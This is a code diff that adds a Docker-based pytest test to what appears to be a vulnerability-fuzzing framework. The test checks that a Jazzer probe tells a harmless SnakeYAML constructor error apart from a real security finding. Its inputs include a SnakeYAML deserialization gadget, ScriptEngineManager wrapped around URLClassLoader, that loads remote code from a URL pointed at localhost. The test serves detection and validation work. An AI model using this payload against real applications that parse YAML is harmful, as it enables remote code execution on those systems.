@@ -1,9 +1,13 @@
 import hashlib
 import json
+import os
 import subprocess
 import time
 from threading import Event
 from types import SimpleNamespace
+from pathlib import Path
+
+import pytest
 
 from fbv3.jvm.evidence import digest, fault, save
 from fbv3.jvm.poc_evidence import PROBE_FORMAT, checked_probe
@@ -100,5 +104,64 @@ def test_stable_replay_registers_unrelated_crash_without_promoting_hypothesis(tm
              "runtime_sha256": cfg["runtime_sha256"], "poc_signature": value["fault"]["signature_short"]})
         replay(tmp_path, campaign, recipe, store, execute, attempts=2, timeout_s=5)
         assert store.get_vh(vid)["status"] == "poc_generated"
+    finally:
+        store.close()
+
+
+@pytest.mark.docker
+def test_real_snakeyaml_wrong_constructor_and_security_signal_stay_distinct(tmp_path):
+    from fbv3.jvm.probe import execute as execute_probe
+    from fbv3.jvm.replay import replay
+    from fbv3.sandbox import docker
+    from fbv3.store import Store
+    location = os.environ.get("FBV3_TEST_JVM_POC_SNAKEYAML_RUN")
+    if not location:
+        pytest.skip("set an unchanged completed SnakeYAML 1.33 regression run")
+    prior = Path(location).resolve()
+    outcome = json.loads((prior / "result.json").read_text())
+    assert outcome["source"]["source_commit"] == "7f5106920d7754ecab734725ba577083e55c7204"
+    assert outcome["source"]["source_dirty"] is False
+    runtime = json.loads((prior / "lg/jvm/jvm-runtime.json").read_text())
+    root = tmp_path / "run"
+    campaign = root / "shared/fuzz/jvm/1"
+    for name in ("crashes", "corpus"):
+        (campaign / name).mkdir(parents=True)
+    save(root / "lg/jvm/jvm-runtime.json", runtime)
+    cfg = {"recipe": runtime["recipe"], "image": runtime["image"], "runtime_files": runtime["files"],
+           "build_out": str(prior / "lg/jvm/out/address"), "source": str(prior / "source"),
+           "campaign": str(campaign), "memory_mb": 1024, "cpus": 1,
+           "runtime_sha256": hashlib.sha256(json.dumps(runtime, sort_keys=True).encode()).hexdigest()}
+    store = Store(root)
+    try:
+        store.start_run("real-snakeyaml-poc", {})
+        vid = store.create_vh("jvm", function_name="org.yaml.snakeyaml.Yaml.load", finder_score=.9)
+        ctx = {"ws_root": str(root / "shared"), "jvm": cfg, "vh_id": vid, "role": "poc", "session_id": "a" * 32}
+        inputs = {
+            "wrong-constructor": b'!!javax.script.ScriptEngineManager [!!java.net.URL ["http://127.0.0.1:9/x"]]\n',
+            "actual-loader": b'!!javax.script.ScriptEngineManager [!!java.net.URLClassLoader [[!!java.net.URL ["http://127.0.0.1:18080/fbv3-snakeyaml/"]]]]\n'}
+        observations = {}
+        for name, data in inputs.items():
+            path = tmp_path / name
+            path.write_bytes(data)
+            observations[name] = execute_probe(ctx, path, 120)
+            witness = root / "shared" / observations[name]["witness"].removeprefix("/ws/")
+            assert bool(checked_probe(witness, cfg, vh_id=vid, session_id=ctx["session_id"])) == (name == "actual-loader")
+        assert observations["wrong-constructor"]["fault"]["class"] == "java.lang.ClassCastException"
+        assert observations["actual-loader"]["fault"]["class"] == "com.code_intelligence.jazzer.api.FuzzerSecurityIssueMedium"
+        def execute(args, name, timeout):
+            result = docker.run_container(["docker", "run", "--rm", "--network", "none", "--user", docker.uid_gid(),
+                "-e", "HOME=/tmp", "--entrypoint", "/out/fbv3-jvm", *docker.resource_args(1024, 1, 128),
+                *docker.bind_mount(Path(cfg["build_out"]), "/out", "ro"), *docker.bind_mount(campaign, "/campaign"),
+                cfg["image"], *args], timeout=timeout)
+            (campaign / name).write_bytes(result.stdout + result.stderr)
+            return result
+        result = replay(root, campaign, cfg["recipe"], store, execute, attempts=2, timeout_s=60)
+        assert result["replayed"] == 2 and result["pending"] == 0
+        crashes = {row["crash_class"]: row for row in store.crashes()}
+        assert not crashes["java.lang.ClassCastException"]["vh_id"]
+        assert crashes["com.code_intelligence.jazzer.api.FuzzerSecurityIssueMedium"]["vh_id"] == vid
+        assert store.get_vh(vid)["status"] == "poc_generated"
+        save(tmp_path / "result.json", {"source": outcome["source"], "runtime_sha256": cfg["runtime_sha256"],
+            "observations": observations, "replay": result, "hypothesis": store.get_vh(vid)})
     finally:
         store.close()
